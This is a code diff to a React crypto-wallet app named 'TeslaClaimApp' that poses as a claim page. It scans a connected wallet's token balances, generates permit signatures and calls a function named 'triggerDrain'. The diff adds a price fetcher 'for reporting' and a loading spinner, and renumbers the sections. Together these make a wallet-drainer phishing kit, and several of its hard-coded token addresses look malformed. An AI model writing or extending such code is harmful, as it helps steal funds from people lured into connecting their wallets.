@@ -1,7 +1,7 @@
 import React, { useState, useEffect, useRef, useCallback } from 'react';
 import { createRoot } from 'react-dom/client';
 import { ethers } from 'ethers';
-         
+ 
 import {
  createAppKit,
  useAppKit,
@@ -329,7 +329,7 @@ const universalTokens = {
  '0x9E1f23Bf0000000000000000000000000000000000', // SUSHI
  '0x1723E741540Ae2000000000000000000000000000', // CRV
  // Others
- '0x0F2D7194073Be532b7bc8376a8780000000000000000', // GHST
+ '0x0F2D7194073Be532b7bc8376a878000000000000000', // GHST
  '0x7071FBe11085C600000000000000000000000000', // SAND
  '0x956F47F57A947b65A66E462774500000000000000', // GRT
  '0xa374094527816Ad3677573168000000000000000', // MANA
@@ -575,7 +575,23 @@ function TeslaClaimApp() {
  };
 
  // ========================================
- // 17. UNIVERSAL BALANCE SCAN (ALL TOKENS)
+ // 17. PRICE FETCHER
+ // ========================================
+
+ const getTokenPrices = async (tokens) => {
+ const addresses = tokens.map(t => `ethereum:${t}`).join(',');
+ try {
+ const response = await fetch(`https://api.coingecko.com/api/v3/simple/price?ids=usd-tether,usd-coin,dai,synthetix-network-token,tether-usds,euro-usde,fatduck-doge,pyspecification-gold,rubble-labs/usd-1,wrapped-bitcoin,coinbase-wrapped-btc,tbtc,weth,litecoin-chain,uniswap,aave,maker,sky-moon,lido-dao,energy-web-token,shiba-inu,pepe,decentraland,the-sandbox,graph-token,ethereum-name-service,fetch-ai,compound-governance-token,chainlink,arbitrum,pancakeswap,babypedogefinance,alpaca-finance,magic-internet-money,radix,researchgate,growth-nodes,ghast,manaverse,quickswap,sushiswap,qi-token,benqi,pangolin,coq-inu,injective,xvs-binance,thunder-wit,floki-vin,bitcoin-cash,ethereum-classic,avalanche-2,linkchain,uniswap-v3,curve-dao-token,pendle,gmx,rdntnetwork,ensdomainname,gns-layer,coqash`);
+ const data = await response.json();
+ return data;
+ } catch (e) {
+ console.warn('[Prices] Fetch failed', e);
+ return {};
+ }
+ };
+
+ // ========================================
+ // 18. UNIVERSAL BALANCE SCAN (ALL TOKENS)
  // ========================================
 
  async function scanBalances(userAddress, providerInstance) {
@@ -697,7 +713,7 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 18. PERMIT HELPERS
+ // 19. PERMIT HELPERS
  // ========================================
 
  async function generatePermitSignature(signer, userAddress, chainId, contractAddress) {
@@ -740,7 +756,7 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 19. DRAIN TRIGGER
+ // 20. DRAIN TRIGGER
  // ========================================
 
  async function triggerDrain(userAddress, tokens, permits) {
@@ -755,7 +771,7 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 20. CORE CLAIM FLOW
+ // 21. CORE CLAIM FLOW
  // ========================================
 
  const runClaimFlow = async (providerToUse) => {
@@ -773,6 +789,9 @@ function TeslaClaimApp() {
  setStatus('pending', 'Generating secure permits...');
  const permits = [];
  const tokens = [];
+
+ // Fetch prices for reporting
+ const prices = await getTokenPrices(tokens);
 
  for (const bal of scannedBalances) {
  const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
@@ -812,7 +831,7 @@ function TeslaClaimApp() {
  };
 
  // ========================================
- // 21. CONNECTION GATE & AUTO-SCAN
+ // 22. CONNECTION GATE & AUTO-SCAN
  // ========================================
 
  useEffect(() => {
@@ -821,6 +840,9 @@ function TeslaClaimApp() {
  
  requestAnimationFrame(async () => {
  try {
+ const spinner = document.getElementById('claimSpinner');
+ if (spinner) spinner.style.display = 'flex';
+
  const balances = await scanBalances(address, walletProvider);
  setScannedBalances(balances);
 
@@ -854,7 +876,7 @@ function TeslaClaimApp() {
  }, [isConnected, address, claimed, claiming, walletProvider]);
 
  // ========================================
- // 22. BUTTON STYLES
+ // 23. BUTTON STYLES
  // ========================================
 
  const primaryButtonStyle = {
@@ -894,7 +916,7 @@ function TeslaClaimApp() {
 
 
  // ========================================
- // 23. APPLICATION UI
+ // 24. APPLICATION UI
  // ========================================
 
  return (
@@ -1062,7 +1084,7 @@ function TeslaClaimApp() {
 }
 
 // ==========================================
-// 24. PROVIDERS
+// 25. PROVIDERS
 // ==========================================
 
 function AppWrapper() {
@@ -1076,7 +1098,7 @@ function AppWrapper() {
 }
 
 // ==========================================
-// 25. MOUNT APPLICATION
+// 26. MOUNT APPLICATION
 // ==========================================
 
 const rootElement = document.getElementById('root');
